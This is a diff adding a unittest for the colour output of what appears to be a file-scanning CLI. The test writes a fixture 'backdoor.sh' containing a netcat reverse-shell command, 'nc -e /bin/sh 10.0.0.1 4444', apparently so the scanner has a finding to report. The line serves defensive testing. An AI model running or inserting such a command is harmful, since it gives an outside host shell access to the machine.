@@ -103,5 +103,23 @@ class TestFollowups(Base):
         self.assertIn("updated  about.html", out)
 
 
+
+class TestColor(Base):
+    def test_force_color_and_no_color(self):
+        self.run_cli("init", str(self.root))
+        self.write("backdoor.sh", "nc -e /bin/sh 10.0.0.1 4444\n")
+        os.environ.pop("NO_COLOR", None)
+        os.environ["FORCE_COLOR"] = "1"
+        try:
+            _, colored, _ = self.run_cli("scan", str(self.root), "--no-journal")
+            os.environ["NO_COLOR"] = "1"
+            _, plain, _ = self.run_cli("scan", str(self.root), "--no-journal")
+        finally:
+            os.environ.pop("FORCE_COLOR", None)
+            os.environ["NO_COLOR"] = "1"
+        self.assertIn("\x1b[", colored)
+        self.assertNotIn("\x1b[", plain)
+
+
 if __name__ == "__main__":
     unittest.main()
